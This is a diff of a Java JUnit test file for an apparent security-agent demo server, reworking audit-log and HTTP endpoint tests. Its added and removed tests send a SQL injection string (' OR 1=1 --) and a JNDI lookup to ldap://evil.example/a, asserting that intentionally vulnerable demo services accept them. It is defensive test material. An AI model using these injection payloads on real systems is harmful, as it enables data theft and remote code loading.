@@ -1,13 +1,9 @@
 package io.byterules.demo;
 
+import io.byterules.bootstrap.AuditEvent;
 import io.byterules.demo.audit.AuditLogBuffer;
 import io.byterules.demo.bundle.BundleDescriptor;
 import io.byterules.demo.bundle.BundleManager;
-import io.byterules.demo.service.CustomerService;
-import io.byterules.demo.service.JndiLookupService;
-import io.byterules.demo.service.PaymentService;
-import io.byterules.demo.service.ServiceOutcome;
-import io.byterules.demo.service.SqlQueryService;
 import io.byterules.demo.web.DemoServer;
 import org.junit.jupiter.api.Test;
 import org.junit.jupiter.api.io.TempDir;
@@ -21,8 +17,8 @@ import java.net.HttpURLConnection;
 import java.net.URL;
 import java.nio.charset.StandardCharsets;
 import java.nio.file.Path;
+import java.time.Instant;
 import java.util.List;
-import java.util.Map;
 
 import static org.junit.jupiter.api.Assertions.assertEquals;
 import static org.junit.jupiter.api.Assertions.assertTrue;
@@ -49,35 +45,18 @@ class DemoServerAndServicesTest {
 
         buffer.clear();
         assertEquals(0, buffer.size());
-    }
 
-    @Test
-    void demoServicesReturnExpectedResultsWithoutAgent() {
-        SqlQueryService sqlService = new SqlQueryService();
-        ServiceOutcome safeSql = sqlService.findCustomersByUsername("alice");
-        assertEquals(ServiceOutcome.Status.ALLOWED, safeSql.getStatus());
-        assertTrue(safeSql.getOutput().contains("Alice Mercer"));
-
-        ServiceOutcome sqli = sqlService.findCustomersByUsername("' OR 1=1 --");
-        assertEquals(ServiceOutcome.Status.ALLOWED, sqli.getStatus());
-        assertTrue(sqli.getOutput().contains("Bob Vance"));
-
-        JndiLookupService jndiService = new JndiLookupService();
-        ServiceOutcome localJndi = jndiService.lookup("java:comp/env/demo");
-        assertEquals(ServiceOutcome.Status.ALLOWED, localJndi.getStatus());
-        assertTrue(localJndi.getOutput().contains("DemoDataSource"));
-
-        ServiceOutcome remoteJndi = jndiService.lookup("ldap://evil.example/a");
-        assertEquals(ServiceOutcome.Status.ALLOWED, remoteJndi.getStatus());
-        assertTrue(remoteJndi.getOutput().contains("SimulatedRemoteReference"));
-
-        PaymentService paymentService = new PaymentService();
-        assertTrue(paymentService.transfer(500.0, "acme").contains("500.00"));
-        assertTrue(paymentService.checkGatewayHealth().contains("Gateway healthy"));
-
-        CustomerService customerService = new CustomerService();
-        Map<String, String> profile = customerService.getCustomerProfile("cust-1001");
-        assertEquals("123-45-6789", profile.get("ssn"));
+        buffer.audit(new AuditEvent(
+                Instant.parse("2026-01-01T00:00:00Z"),
+                "b1",
+                "r1",
+                "AUDIT",
+                "sig",
+                "alice",
+                "event-msg"));
+        List<String> eventEntries = buffer.getRecentEntries();
+        assertEquals(1, eventEntries.size());
+        assertTrue(eventEntries.get(0).startsWith("[ByteRules][AUDIT]["));
     }
 
     @Test
@@ -118,9 +97,17 @@ class DemoServerAndServicesTest {
             assertEquals(200, sqlResp.status);
             assertTrue(sqlResp.body.contains("Alice Mercer"));
 
+            HttpResponse sqliResp = post(baseUrl + "/api/sql", "username=%27+OR+1%3D1+--");
+            assertEquals(200, sqliResp.status);
+            assertTrue(sqliResp.body.contains("Bob Vance"));
+
             HttpResponse jndiResp = post(baseUrl + "/api/jndi", "name=java%3Acomp%2Fenv%2Fdemo");
             assertEquals(200, jndiResp.status);
             assertTrue(jndiResp.body.contains("DemoDataSource"));
+
+            HttpResponse remoteJndiResp = post(baseUrl + "/api/jndi", "name=ldap%3A%2F%2Fevil.example%2Fa");
+            assertEquals(200, remoteJndiResp.status);
+            assertTrue(remoteJndiResp.body.contains("SimulatedRemoteReference"));
 
             HttpResponse transferResp = post(baseUrl + "/api/transfer", "principal=alice%3AUSER&amount=500&recipient=acme");
             assertEquals(200, transferResp.status);
